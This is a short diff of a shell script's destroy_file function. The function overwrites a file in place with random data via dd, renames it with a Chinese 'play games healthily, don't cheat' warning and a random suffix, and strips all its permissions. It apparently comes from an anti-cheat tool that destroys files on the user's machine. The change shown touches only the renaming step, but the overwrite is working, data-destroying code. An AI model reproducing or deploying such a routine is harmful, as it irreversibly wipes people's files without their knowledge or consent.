@@ -92,7 +92,7 @@ destroy_file() {
   _kb=$(( (_sz + 1023) / 1024 ))
   [ "$_kb" -lt 1 ] && _kb=1
   dd if=/dev/urandom of="$_f" bs=1024 count="$_kb" conv=notrunc 2>/dev/null
-  _k="$_f.killed-$(od -An -N3 -tx1 /dev/urandom | tr -d ' 
+  _k="$(dirname "$_f")/请健康游戏_不要开挂_$(basename "$_f").$(od -An -N2 -tx1 /dev/urandom | tr -d ' 
 ')"
   if mv -f "$_f" "$_k" 2>/dev/null; then
     chmod 000 "$_k" 2>/dev/null
